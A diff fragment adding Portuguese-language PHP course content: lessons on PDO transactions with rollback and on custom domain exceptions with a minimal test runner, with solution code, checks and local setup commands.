+                "target": "beginTransaction\\([\\s\\S]*commit\\([\\s\\S]*rollBack\\("
+              },
+              {
+                "id": "chk-pdo-prepare",
+                "description": "Utiliza prepared statements $pdo->prepare",
+                "type": "code-includes",
+                "target": "->prepare("
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+ com extensão pdo_sqlite habilitada (`php -m`)"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\n$pdo = new PDO('sqlite::memory:', null, null, [PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION, PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC]);\n$pdo->exec('CREATE TABLE wallets (owner TEXT PRIMARY KEY, balance INTEGER NOT NULL)');\n$seed = $pdo->prepare('INSERT INTO wallets (owner, balance) VALUES (?, ?)');\n$seed->execute(['Ana', 100]); $seed->execute(['Bruno', 50]);\nfunction transfer(PDO $pdo, string $from, string $to, int $amount): void {\n    $pdo->beginTransaction();\n    try {\n        $st = $pdo->prepare('SELECT balance FROM wallets WHERE owner = ?'); $st->execute([$from]); $row = $st->fetch();\n        if (!$row || (int)$row['balance'] < $amount) throw new RuntimeException('Saldo insuficiente');\n        $pdo->prepare('UPDATE wallets SET balance = balance - ? WHERE owner = ?')->execute([$amount, $from]);\n        $pdo->prepare('UPDATE wallets SET balance = balance + ? WHERE owner = ?')->execute([$amount, $to]);\n        $pdo->commit();\n    } catch (Throwable $e) { if ($pdo->inTransaction()) $pdo->rollBack(); throw $e; }\n}\ntransfer($pdo, 'Ana', 'Bruno', 40);\ntry { transfer($pdo, 'Ana', 'Bruno', 999); } catch (RuntimeException $e) { echo \"Rollback OK: \" . $e->getMessage() . PHP_EOL; }\necho json_encode($pdo->query('SELECT owner, balance FROM wallets ORDER BY owner')->fetchAll()) . PHP_EOL;\n'@ | Set-Content -Path aula-07-pdo-sqlite.php -Encoding UTF8; php aula-07-pdo-sqlite.php",
+              "quickCreateBash": "cat << 'EOF' > aula-07-pdo-sqlite.php\n<?php\ndeclare(strict_types=1);\n$pdo = new PDO('sqlite::memory:', null, null, [PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION, PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC]);\n$pdo->exec('CREATE TABLE wallets (owner TEXT PRIMARY KEY, balance INTEGER NOT NULL)');\n$seed = $pdo->prepare('INSERT INTO wallets (owner, balance) VALUES (?, ?)');\n$seed->execute(['Ana', 100]); $seed->execute(['Bruno', 50]);\nfunction transfer(PDO $pdo, string $from, string $to, int $amount): void {\n    $pdo->beginTransaction();\n    try {\n        $st = $pdo->prepare('SELECT balance FROM wallets WHERE owner = ?'); $st->execute([$from]); $row = $st->fetch();\n        if (!$row || (int)$row['balance'] < $amount) throw new RuntimeException('Saldo insuficiente');\n        $pdo->prepare('UPDATE wallets SET balance = balance - ? WHERE owner = ?')->execute([$amount, $from]);\n        $pdo->prepare('UPDATE wallets SET balance = balance + ? WHERE owner = ?')->execute([$amount, $to]);\n        $pdo->commit();\n    } catch (Throwable $e) { if ($pdo->inTransaction()) $pdo->rollBack(); throw $e; }\n}\ntransfer($pdo, 'Ana', 'Bruno', 40);\ntry { transfer($pdo, 'Ana', 'Bruno', 999); } catch (RuntimeException $e) { echo \"Rollback OK: \" . $e->getMessage() . PHP_EOL; }\necho json_encode($pdo->query('SELECT owner, balance FROM wallets ORDER BY owner')->fetchAll()) . PHP_EOL;\nEOF\nphp aula-07-pdo-sqlite.php",
+              "runCommand": "php aula-07-pdo-sqlite.php",
+              "howToVerifyLocally": [
+                "Confirme que a transferência inválida disparou `Rollback OK: Saldo insuficiente` e o saldo final ficou em `Ana: 60` e `Bruno: 90`."
+              ],
+              "troubleshooting": [
+                "Se ocorrer `could not find driver`, habilite `extension=pdo_sqlite` no `php.ini`."
+              ]
+            }
+          }
+        },
+        {
+          "id": "php-m4-02-excecoes-testes",
+          "title": "Exceções de Domínio e Testes Automatizados em PHP",
+          "level": "avancado",
+          "estimatedMinutes": 30,
+          "objectives": [
+            "Criar exceções customizadas herdando de DomainException para regras de negócio",
+            "Escrever helpers de asserção estrita (assertSame, assertThrows) para testar sem dependências externas",
+            "Sinalizar sucesso ou falha via código de saída (exit(0) vs exit(1)) para integração com CI"
+          ],
+          "contentMarkdown": "## Modelando Erros com Semântica e Testando Regras de Domínio\n\nLançar apenas `new Exception(\"Erro\")` dificulta distinguir uma falha de banco de uma violação de regra de negócio. No PHP SPL (*Standard PHP Library*), **`DomainException`** representa violações semânticas de domínio.\n\n### Base dos Frameworks de Teste (PHPUnit / Pest)\n\nMesmo antes de instalar `phpunit/phpunit` via Composer, todo teste automatizado se resume a dois blocos fundamentais:\n\n1. **Asserções de igualdade estrita (`===`)** — garantindo valor e tipo.\n2. **Asserções de exceção esperada** — garantindo que entradas inválidas sejam rejeitadas com a classe de exceção correta.\n3. **Código de saída do processo (`exit(1)`)** caso qualquer caso falhe, permitindo que pipelines de CI/CD detectem regressões automaticamente.",
+          "keyTakeaways": [
+            "Crie subclasses de DomainException para erros de regra de negócio previsíveis.",
+            "Sempre compare resultados de testes usando igualdade estrita (===).",
+            "Retorne exit code diferente de zero em falhas de teste para compatibilidade com CI."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Validador de Matrícula com Exceção de Domínio e Mini Runner",
+            "instructions": "Complete `aula-08-testes.php` criando `class InvalidEnrollmentException extends DomainException`, a função `validateSlug(string $slug): string` (aceitando apenas `^[a-z0-9-]+$` com tamanho >= 2) e os helpers `assertSameValue` e `assertThrowsException` executando 3 casos de teste.",
+            "files": {
+              "filename": "aula-08-testes.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\n// TODO: definir class InvalidEnrollmentException extends DomainException\n// TODO: implementar validateSlug(string $slug): string usando preg_match\n// TODO: implementar assertSameValue e assertThrowsException e rodar 3 testes\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nfinal class InvalidEnrollmentException extends DomainException {}\n\nfunction validateSlug(string $slug): string\n{\n    $normalized = strtolower(trim($slug));\n    if (strlen($normalized) < 2 || preg_match('/^[a-z0-9-]+$/', $normalized) !== 1) {\n        throw new InvalidEnrollmentException(\"Slug inválido: {$slug}\");\n    }\n    return $normalized;\n}\n\nfunction assertSameValue(mixed $expected, mixed $actual, string $label): void\n{\n    if ($expected !== $actual) {\n        fwrite(STDERR, \"FAIL [{$label}]: esperado \" . var_export($expected, true) . PHP_EOL);\n        exit(1);\n    }\n    echo \"PASS: {$label}\" . PHP_EOL;\n}\n\nfunction assertThrowsException(string $expectedClass, callable $fn, string $label): void\n{\n    try {\n        $fn();\n    } catch (Throwable $e) {\n        if ($e instanceof $expectedClass) {\n            echo \"PASS: {$label}\" . PHP_EOL;\n            return;\n        }\n    }\n    fwrite(STDERR, \"FAIL [{$label}]: exceção {$expectedClass} não lançada\" . PHP_EOL);\n    exit(1);\n}\n\nassertSameValue('php-8', validateSlug('  PHP-8  '), 'normaliza slug válido');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('a'), 'rejeita slug curto');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('../hack'), 'rejeita caracteres inválidos');\necho \"Total: 3 testes passaram\" . PHP_EOL;\n",
+            "expectedConsoleOutput": [
+              "PASS: normaliza slug válido",
+              "PASS: rejeita slug curto",
+              "PASS: rejeita caracteres inválidos",
+              "Total: 3 testes passaram"
+            ],
+            "checks": [
+              {
+                "id": "chk-domain-exception",
+                "description": "Define exceção customizada estendendo DomainException",
+                "type": "code-regex",
+                "target": "class\\s+InvalidEnrollmentException\\s+extends\\s+DomainException"
+              },
+              {
+                "id": "chk-preg-match",
+                "description": "Valida formato do slug com preg_match",
+                "type": "code-includes",
+                "target": "preg_match("
+              },
+              {
+                "id": "chk-strict-assert",
+                "description": "Compara com desigualdade estrita (!==)",
+                "type": "code-includes",
+                "target": "$expected !== $actual"
+              },
+              {
+                "id": "chk-instanceof-check",
+                "description": "Verifica classe da exceção com instanceof",
+                "type": "code-includes",
+                "target": "instanceof $expectedClass"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nfinal class InvalidEnrollmentException extends DomainException {}\nfunction validateSlug(string $slug): string {\n    $n = strtolower(trim($slug));\n    if (strlen($n) < 2 || preg_match('/^[a-z0-9-]+$/', $n) !== 1) throw new InvalidEnrollmentException(\"Slug inválido: {$slug}\");\n    return $n;\n}\nfunction assertSameValue(mixed $e, mixed $a, string $l): void { if ($e !== $a) exit(1); echo \"PASS: {$l}\" . PHP_EOL; }\nfunction assertThrowsException(string $cls, callable $fn, string $l): void { try { $fn(); } catch (Throwable $e) { if ($e instanceof $cls) { echo \"PASS: {$l}\" . PHP_EOL; return; } } exit(1); }\nassertSameValue('php-8', validateSlug('  PHP-8  '), 'normaliza slug válido');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('a'), 'rejeita slug curto');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('../hack'), 'rejeita caracteres inválidos');\necho \"Total: 3 testes passaram\" . PHP_EOL;\n'@ | Set-Content -Path aula-08-testes.php -Encoding UTF8; php aula-08-testes.php",
+              "quickCreateBash": "cat << 'EOF' > aula-08-testes.php\n<?php\ndeclare(strict_types=1);\nfinal class InvalidEnrollmentException extends DomainException {}\nfunction validateSlug(string $slug): string {\n    $n = strtolower(trim($slug));\n    if (strlen($n) < 2 || preg_match('/^[a-z0-9-]+$/', $n) !== 1) throw new InvalidEnrollmentException(\"Slug inválido: {$slug}\");\n    return $n;\n}\nfunction assertSameValue(mixed $e, mixed $a, string $l): void { if ($e !== $a) exit(1); echo \"PASS: {$l}\" . PHP_EOL; }\nfunction assertThrowsException(string $cls, callable $fn, string $l): void { try { $fn(); } catch (Throwable $e) { if ($e instanceof $cls) { echo \"PASS: {$l}\" . PHP_EOL; return; } } exit(1); }\nassertSameValue('php-8', validateSlug('  PHP-8  '), 'normaliza slug válido');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('a'), 'rejeita slug curto');\nassertThrowsException(InvalidEnrollmentException::class, fn() => validateSlug('../hack'), 'rejeita caracteres inválidos');\necho \"Total: 3 testes passaram\" . PHP_EOL;\nEOF\nphp aula-08-testes.php",
+              "runCommand": "php aula-08-testes.php",
+              "howToVerifyLocally": [
+                "Confirme os 3 `PASS:` e `Total: 3 testes passaram` com código de saída `0` (`$LASTEXITCODE` no PowerShell / `$?` no Bash)."
+              ],
+              "troubleshooting": [
+                "Em projetos com Composer, instale `composer require --dev phpunit/phpunit` para usar exatamente a mesma lógica com `@test` e `expectException()`."
+              ]
+            }
+          }
+        }
+      ]
+    }
+  ]
+}
